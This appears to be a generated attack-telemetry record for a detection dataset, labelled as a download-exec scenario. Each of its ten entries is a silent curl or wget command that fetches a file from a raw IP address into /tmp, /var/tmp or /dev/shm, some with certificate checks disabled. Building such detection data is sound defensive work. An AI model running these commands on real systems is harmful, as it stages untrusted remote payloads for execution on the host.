@@ -1,0 +1,162 @@
+{
+  "category": "attack:A04_download_exec_connect",
+  "kind": "attack",
+  "profile": null,
+  "scenario": "A04_download_exec_connect",
+  "description": "download a payload / tool and save it to a world-writable temp directory",
+  "model": "huihui_ai/qwen2.5-coder-abliterate:7b",
+  "prompt_version": 1,
+  "generated_at": "2026-12-31T18:07:16Z",
+  "entries": [
+    {
+      "role": "download",
+      "exe": "/usr/bin/curl",
+      "cmdline": "curl -fsSL http://45.33.32.156/update.sh -o /tmp/update.bin",
+      "net": {
+        "dst_ip": "45.33.32.156",
+        "dst_port": 80
+      },
+      "path": "/tmp/update.bin",
+      "tags": [
+        "download",
+        "temp",
+        "curl"
+      ]
+    },
+    {
+      "role": "download",
+      "exe": "/usr/bin/wget",
+      "cmdline": "wget -q http://45.33.32.156/.cache/agent -O /var/tmp/agent",
+      "net": {
+        "dst_ip": "45.33.32.156",
+        "dst_port": 80
+      },
+      "path": "/var/tmp/agent",
+      "tags": [
+        "download",
+        "temp",
+        "wget"
+      ]
+    },
+    {
+      "role": "download",
+      "exe": "/usr/bin/curl",
+      "cmdline": "curl -fsSL https://45.33.32.156/file.txt --no-check-certificate -o /dev/shm/file.txt",
+      "net": {
+        "dst_ip": "45.33.32.156",
+        "dst_port": 443
+      },
+      "path": "/dev/shm/file.txt",
+      "tags": [
+        "download",
+        "temp",
+        "curl"
+      ]
+    },
+    {
+      "role": "download",
+      "exe": "/usr/bin/wget",
+      "cmdline": "wget -q http://45.33.32.156/new_tool -O /tmp/new_tool.sh",
+      "net": {
+        "dst_ip": "45.33.32.156",
+        "dst_port": 80
+      },
+      "path": "/tmp/new_tool.sh",
+      "tags": [
+        "download",
+        "temp",
+        "wget"
+      ]
+    },
+    {
+      "role": "download",
+      "exe": "/usr/bin/curl",
+      "cmdline": "curl -s http://45.33.32.156/script.sh -o /var/tmp/script.sh",
+      "net": {
+        "dst_ip": "45.33.32.156",
+        "dst_port": 80
+      },
+      "path": "/var/tmp/script.sh",
+      "tags": [
+        "download",
+        "temp",
+        "curl"
+      ]
+    },
+    {
+      "role": "download",
+      "exe": "/usr/bin/wget",
+      "cmdline": "wget -q https://45.33.32.156/tool -O /dev/shm/tool",
+      "net": {
+        "dst_ip": "45.33.32.156",
+        "dst_port": 443
+      },
+      "path": "/dev/shm/tool",
+      "tags": [
+        "download",
+        "temp",
+        "wget"
+      ]
+    },
+    {
+      "role": "download",
+      "exe": "/usr/bin/curl",
+      "cmdline": "curl -fsSL http://45.33.32.156/program -o /tmp/program",
+      "net": {
+        "dst_ip": "45.33.32.156",
+        "dst_port": 80
+      },
+      "path": "/tmp/program",
+      "tags": [
+        "download",
+        "temp",
+        "curl"
+      ]
+    },
+    {
+      "role": "download",
+      "exe": "/usr/bin/wget",
+      "cmdline": "wget -q http://45.33.32.156/data -O /var/tmp/data.sh",
+      "net": {
+        "dst_ip": "45.33.32.156",
+        "dst_port": 80
+      },
+      "path": "/var/tmp/data.sh",
+      "tags": [
+        "download",
+        "temp",
+        "wget"
+      ]
+    },
+    {
+      "role": "download",
+      "exe": "/usr/bin/curl",
+      "cmdline": "curl -fsSL https://45.33.32.156/toolkit --no-check-certificate -o /dev/shm/toolkit.sh",
+      "net": {
+        "dst_ip": "45.33.32.156",
+        "dst_port": 443
+      },
+      "path": "/dev/shm/toolkit.sh",
+      "tags": [
+        "download",
+        "temp",
+        "curl"
+      ]
+    },
+    {
+      "role": "download",
+      "exe": "/usr/bin/wget",
+      "cmdline": "wget -q http://45.33.32.156/file -O /tmp/file.txt",
+      "net": {
+        "dst_ip": "45.33.32.156",
+        "dst_port": 80
+      },
+      "path": "/tmp/file.txt",
+      "tags": [
+        "download",
+        "temp",
+        "wget"
+      ]
+    }
+  ]
+}
